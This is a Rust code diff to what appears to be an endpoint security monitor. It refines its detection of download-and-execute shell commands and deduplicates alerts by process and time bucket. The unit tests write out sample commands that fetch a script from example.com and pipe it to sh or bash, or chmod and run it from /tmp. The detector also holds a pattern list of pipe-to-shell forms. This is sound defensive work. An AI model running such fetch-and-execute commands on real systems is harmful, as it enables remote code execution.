@@ -6,8 +6,47 @@ use crate::core::respond::policy::Action;
 use crate::core::util::text::truncate;
 use crate::model::{ProcInfo, Severity, Shared};
 
-use super::engine::{mark, push_alert, push_alert_with_attack};
+use super::engine::{
+    dedup_bucket, mark, process_dedup_id, push_alert, push_alert_with_attack,
+};
 use super::registry;
+
+/// 判断命令是否真的存在“下载后执行”链路，而不是仅仅同时出现 curl/wget 与 /tmp/ / Shell download-and-execute check
+fn is_shell_download_exec(cmd_l: &str) -> bool {
+    let has_dl = cmd_l.contains("curl ")
+        || cmd_l.starts_with("curl")
+        || cmd_l.contains("wget ")
+        || cmd_l.starts_with("wget");
+    if !has_dl {
+        return false;
+    }
+    const PIPE_TO_SHELL: &[&str] = &[
+        "| sh",
+        "|sh",
+        "| bash",
+        "|bash",
+        "| zsh",
+        "|zsh",
+        "| /bin/sh",
+        "| /bin/bash",
+        "| sudo sh",
+        "| sudo bash",
+    ];
+    if PIPE_TO_SHELL.iter().any(|p| cmd_l.contains(p)) {
+        return true;
+    }
+    if cmd_l.contains("sh ./")
+        || cmd_l.contains("bash ./")
+        || cmd_l.contains("sh /tmp/")
+        || cmd_l.contains("bash /tmp/")
+        || cmd_l.contains("sh /private/tmp/")
+        || cmd_l.contains("bash /private/tmp/")
+    {
+        return true;
+    }
+    cmd_l.contains("chmod +x")
+        && (cmd_l.contains("/tmp/") || cmd_l.contains("/private/tmp/") || cmd_l.contains("./"))
+}
 
 /// 对单个进程执行命令行特征规则与组合条件检测
 pub(super) fn detect_command_rules(
@@ -19,9 +58,18 @@ pub(super) fn detect_command_rules(
     cmd_l: &str,
     installer: bool,
 ) {
+    let exe = p.executable_path.clone().unwrap_or_default();
+    let bucket = dedup_bucket();
+    let proc_key = process_dedup_id(name, &exe);
+    let exceptions = registry::rule_exceptions();
+
     // 1) 命令行特征规则（外置 YAML 规则）
     for rule in registry::command_rules().iter() {
-        if cmd_l.contains(&rule.pattern) {
+        if cmd_l.contains(&rule.pattern)
+            && !exceptions
+                .iter()
+                .any(|e| e.matches(&rule.title, name, &exe, cmd_l))
+        {
             push_alert_with_attack(
                 s,
                 actions,
@@ -31,7 +79,7 @@ pub(super) fn detect_command_rules(
                 &format!("PID {} {} | {}", p.process_id, name, truncate(cmd, 220)),
                 Some(p.process_id),
                 None,
-                format!("cmd:{}:{}", p.process_id, rule.title),
+                format!("cmd:{}:{}:{}", rule.title, proc_key, bucket),
                 rule.attack.clone(),
             );
             mark(s, p.process_id, &rule.title);
@@ -53,7 +101,7 @@ pub(super) fn detect_command_rules(
             &format!("PID {} {} | {}", p.process_id, name, truncate(cmd, 220)),
             Some(p.process_id),
             None,
-            format!("syshealth:{}", p.process_id),
+            format!("syshealth:{}:{}", proc_key, bucket),
         );
         mark(s, p.process_id, "SysHealth 伪装持久化");
     }
@@ -77,7 +125,7 @@ pub(super) fn detect_command_rules(
             ),
             Some(p.process_id),
             None,
-            format!("sccreate:{}", p.process_id),
+            format!("sccreate:{}:{}", proc_key, bucket),
         );
         mark(s, p.process_id, "创建服务");
     }
@@ -101,7 +149,7 @@ pub(super) fn detect_command_rules(
             ),
             Some(p.process_id),
             None,
-            format!("runkey:{}", p.process_id),
+            format!("runkey:{}:{}", proc_key, bucket),
         );
         mark(s, p.process_id, "写入 Run 键");
     }
@@ -125,7 +173,7 @@ pub(super) fn detect_command_rules(
             ),
             Some(p.process_id),
             None,
-            format!("netuser:{}", p.process_id),
+            format!("netuser:{}:{}", proc_key, bucket),
         );
         mark(s, p.process_id, "创建本地账户");
     }
@@ -149,13 +197,11 @@ pub(super) fn detect_command_rules(
             ),
             Some(p.process_id),
             None,
-            format!("iisreset:{}", p.process_id),
+            format!("iisreset:{}:{}", proc_key, bucket),
         );
         mark(s, p.process_id, "停止 IIS");
     }
-    if (cmd_l.contains("curl ") || cmd_l.contains("wget "))
-        && (cmd_l.contains("sh ./") || cmd_l.contains("| sh") || cmd_l.contains("/tmp/"))
-    {
+    if is_shell_download_exec(cmd_l) {
         // 脚本安装 / 开发环境初始化很常见；命中伪装特征时仍保持严重
         let disguised = cmd_l.contains("syshealth") || cmd_l.contains("base64");
         push_alert(
@@ -175,7 +221,7 @@ pub(super) fn detect_command_rules(
             &format!("PID {} {} | {}", p.process_id, name, truncate(cmd, 220)),
             Some(p.process_id),
             None,
-            format!("shload:{}", p.process_id),
+            format!("shload:{}:{}", proc_key, bucket),
         );
         mark(s, p.process_id, "下载执行 Shell 载荷");
     }
@@ -205,7 +251,7 @@ pub(super) fn detect_command_rules(
             ),
             Some(p.process_id),
             None,
-            format!("schtasks:{}", p.process_id),
+            format!("schtasks:{}:{}", proc_key, bucket),
         );
         mark(s, p.process_id, "创建可疑计划任务");
     }
@@ -234,8 +280,32 @@ pub(super) fn detect_command_rules(
             ),
             Some(p.process_id),
             None,
-            format!("launchctl:{}", p.process_id),
+            format!("launchctl:{}:{}", proc_key, bucket),
         );
         mark(s, p.process_id, "launchd 可疑持久化");
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn shell_snapshot_with_tmp_arg_is_not_download_exec() {
+        let cmd = "/bin/zsh -c . '/Users/a/.trae-cn/toolhost/native-runcommand-snapshots/process-1/zsh-profile-snapshot.sh' 2>/dev/null || true; export TMPDIR=/tmp; curl -s http://example.com/config";
+        assert!(!is_shell_download_exec(&cmd.to_ascii_lowercase()));
+    }
+
+    #[test]
+    fn detects_real_download_and_execute() {
+        assert!(is_shell_download_exec("curl -fsSL http://example.com/a.sh | sh"));
+        assert!(is_shell_download_exec("wget -qO- http://example.com/a.sh | bash"));
+        assert!(is_shell_download_exec(
+            "curl -o /tmp/a.sh http://example.com/a.sh && chmod +x /tmp/a.sh && /tmp/a.sh"
+        ));
+        assert!(is_shell_download_exec(
+            "curl -fsSL http://example.com/a.sh -o /tmp/a && sh /tmp/a"
+        ));
+        assert!(!is_shell_download_exec("curl -fsSL http://example.com/data.json"));
     }
 }
